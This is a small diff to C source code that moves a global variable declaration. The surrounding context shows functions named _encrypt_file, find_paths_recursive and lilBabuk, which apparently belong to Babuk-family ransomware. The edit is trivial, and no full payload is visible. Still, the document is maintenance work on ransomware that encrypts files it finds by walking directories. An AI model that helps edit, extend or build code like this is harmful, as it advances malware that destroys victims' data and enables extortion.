@@ -449,6 +449,7 @@ DWORDLONG _encrypt_file(WCHAR* filePath) {
     return done;
 }
 
+static volatile LONG g_pend;
 static BOOL _has_ci(const WCHAR* s, const WCHAR* n) {
     int ln = lstrlenW(n); int ls = lstrlenW(s); if (ln > ls) return FALSE;
     for (int i = 0; i + ln <= ls; i++) if (_prefix_ci(s + i, n, ln)) return TRUE;
@@ -651,7 +652,6 @@ void find_paths_recursive(LPWSTR dirPath)
     }
 }
 
-static volatile LONG g_pend;
 DWORD WINAPI lilBabuk(LPVOID lpData) {
     INT iError = 0;
     WCHAR* path = 0;
